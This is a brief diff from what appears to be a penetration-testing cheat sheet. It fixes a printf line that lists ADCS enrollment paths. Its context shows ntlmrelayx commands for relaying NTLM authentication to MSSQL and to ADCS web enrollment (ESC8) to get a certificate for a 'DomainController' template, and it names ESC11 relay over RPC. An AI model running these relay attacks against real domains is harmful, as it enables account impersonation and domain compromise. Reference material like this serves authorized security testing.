@@ -63,7 +63,7 @@ ntlmrelayx.py -t mssql://<ip> -smb2support -socks
 # relay to ADCS web enrollment (ESC8) for a cert
 ntlmrelayx.py -t <http_proto>://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs --template <target_template>
 
-$ ca_path: printf" "/certsrv/certfnsh.asp\n/certsrv/certrqus.asp" --- --expand
+$ ca_path: printf "/certsrv/certfnsh.asp\n/certsrv/certrqus.asp" --- --expand
 $ target_template: echo "DomainController"
 
 # relay to ADCS over RPC (ESC11)
